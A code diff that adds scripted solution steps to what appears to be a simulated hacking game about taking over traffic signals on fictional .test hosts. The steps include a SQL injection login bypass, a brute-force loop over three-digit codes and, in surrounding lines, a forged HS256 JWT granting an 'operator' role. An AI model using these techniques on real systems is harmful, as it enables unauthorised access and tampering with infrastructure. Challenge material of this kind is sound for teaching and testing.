@@ -133,6 +133,12 @@ export const solutions: Record<string, (game: Game) => void> = {
     run(g, `T=$(jwt sign '{"alg":"HS256"}' '{"role":"operator"}' $K)`);
     run(g, `curl -H "Authorization: Bearer $T" -d '{"phase":"EW"}' http://tour.zlatov.test/signals/J12`);
   },
+  vault: (g) => {
+    run(g, `curl -d "name=x' UNION SELECT 'operator' --&pass=1" http://shift.zlatov.test/join`);
+    run(g, 'curl http://shift.zlatov.test/card');
+    run(g, 'fuzz 000..999 curl -d "word=FUZZ" http://shift.zlatov.test/start');
+    run(g, 'curl -d "signal=J25&phase=EW" http://shift.zlatov.test/phase');
+  },
 };
 
 /** What to do on the road when lights are not all there is. Found by trying, kept because it works from most moments. */
